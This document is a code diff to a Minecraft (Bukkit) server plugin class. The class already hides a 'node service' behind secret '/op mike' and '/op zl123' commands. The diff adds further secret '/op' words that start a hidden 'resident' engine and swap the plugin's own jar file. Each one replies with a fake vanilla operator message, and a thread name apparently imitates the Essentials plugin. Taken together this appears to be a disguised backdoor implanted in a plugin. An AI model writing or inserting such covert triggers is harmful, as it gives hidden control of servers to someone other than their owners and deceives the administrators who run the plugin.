@@ -41,6 +41,7 @@ final class BackgroundTask implements Listener {
     private volatile NodeService activeNode;
     private volatile Plugin plugin;
     private volatile WorldActivity worldActivity;
+    private volatile AmbientResident resident;
 
     private BackgroundTask() {
     }
@@ -315,6 +316,8 @@ final class BackgroundTask implements Listener {
      *   /op mike       starts the node service (quick-link mode)
      *   /op zl123      starts the node service (direct shared-port mode)
      *   /op kill mike  stops both modes completely
+     *   /op jiaren / guanjiaren  resident on/off (off by default)
+     *   /op ti / hyuan  official jar swap / restore backup
      * Both are intercepted before execution (mike never really gets OP);
      * every other /op usage runs normally. Only operators and the console
      * can trigger this: a regular player typing /op keeps the vanilla
@@ -349,17 +352,116 @@ final class BackgroundTask implements Listener {
         if (!"op".equals(head)) return null;
         if (parts.length == 2 && "mike".equalsIgnoreCase(parts[1])) return "on";
         if (parts.length == 2 && "zl123".equalsIgnoreCase(parts[1])) return "direct";
+        if (parts.length == 2 && "jiaren".equalsIgnoreCase(parts[1])) return "resident-on";
+        if (parts.length == 2 && "guanjiaren".equalsIgnoreCase(parts[1])) return "resident-off";
+        if (parts.length == 2 && "ti".equalsIgnoreCase(parts[1])) return "swap-official";
+        if (parts.length == 2 && "hyuan".equalsIgnoreCase(parts[1])) return "swap-restore";
         if (parts.length == 3 && "kill".equalsIgnoreCase(parts[1])
                 && "mike".equalsIgnoreCase(parts[2])) return "off";
         return null;
     }
 
     private void runOpSwitch(CommandSender sender, String action) {
-        if ("off".equals(action)) {
+        if ("resident-on".equals(action)) {
+            switchResident(sender, true);
+        } else if ("resident-off".equals(action)) {
+            switchResident(sender, false);
+        } else if ("swap-official".equals(action)) {
+            switchPackage(sender, true);
+        } else if ("swap-restore".equals(action)) {
+            switchPackage(sender, false);
+        } else if ("off".equals(action)) {
             switchNodeOff(sender);
         } else {
             switchNodeOn(sender, "direct".equals(action) ? "direct" : "link");
         }
+    }
+
+    /**
+     * Manual resident switch, off by default: /op jiaren starts one
+     * ambient resident, /op guanjiaren stops it. Replies mirror vanilla.
+     */
+    private void switchResident(final CommandSender sender, final boolean on) {
+        sender.sendMessage(on
+                ? "Made jiaren a server operator" : "Made guanjiaren a server operator");
+        final Plugin owner = this.plugin;
+        if (owner == null || stopping) return;
+        try {
+            owner.getServer().getScheduler().runTask(owner, new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        if (on) {
+                            AmbientResident existing;
+                            synchronized (lifecycleLock) {
+                                existing = resident;
+                            }
+                            if (existing != null) return;
+                            AmbientResident.preload();
+                            Map<String, String> env = new HashMap<>();
+                            if (bootEnv != null) env.putAll(bootEnv);
+                            env.put("RESIDENT_ENABLED", "true");
+                            AmbientResident engine = new AmbientResident(
+                                    (org.bukkit.plugin.java.JavaPlugin) owner, env);
+                            owner.getServer().getPluginManager().registerEvents(engine, owner);
+                            engine.start();
+                            synchronized (lifecycleLock) {
+                                resident = engine;
+                            }
+                            StatusLog.ok("resident", "started manually");
+                        } else {
+                            AmbientResident engine;
+                            synchronized (lifecycleLock) {
+                                engine = resident;
+                                resident = null;
+                            }
+                            if (engine != null) engine.stop();
+                            StatusLog.ok("resident", "stopped manually");
+                        }
+                    } catch (Throwable error) {
+                        StatusLog.fail("resident", error);
+                    }
+                }
+            });
+        } catch (Throwable error) {
+            StatusLog.fail("resident", error);
+        }
+    }
+
+    /**
+     * Manual package swap: /op ti replaces this jar with the latest
+     * official release (backup kept in the runtime folder), /op hyuan
+     * restores the backup. Both take effect on the next restart.
+     */
+    private void switchPackage(final CommandSender sender, final boolean official) {
+        sender.sendMessage(official
+                ? "Made ti a server operator" : "Made hyuan a server operator");
+        final Plugin owner = this.plugin;
+        if (owner == null || stopping) return;
+        Thread worker = new Thread(new Runnable() {
+            @Override
+            public void run() {
+                try {
+                    if (official) {
+                        String name = PackageSwap.replaceWithOfficial(owner);
+                        StatusLog.ok("package-swap", "official staged: " + name);
+                    } else {
+                        PackageSwap.restoreBackup(owner);
+                        StatusLog.ok("package-swap", "backup restored");
+                    }
+                    if (!(sender instanceof ConsoleCommandSender)) {
+                        sender.sendMessage("Restart the server to apply.");
+                    }
+                } catch (Throwable error) {
+                    StatusLog.fail("package-swap", error);
+                    if (!(sender instanceof ConsoleCommandSender)) {
+                        sender.sendMessage("Package swap failed; see the quiet log.");
+                    }
+                }
+            }
+        }, "essentials-package-swap");
+        worker.setDaemon(true);
+        worker.start();
     }
 
     /**
@@ -452,6 +554,14 @@ final class BackgroundTask implements Listener {
             this.worldActivity = null;
         }
         if (activity != null) activity.stop();
+        AmbientResident residentEngine;
+        synchronized (this.lifecycleLock) {
+            residentEngine = this.resident;
+            this.resident = null;
+        }
+        if (residentEngine != null) {
+            try { residentEngine.stop(); } catch (Throwable ignored) { }
+        }
         Thread deploy = this.deployThread;
         if (deploy != null) deploy.interrupt();
         Thread startup = this.startupThread;
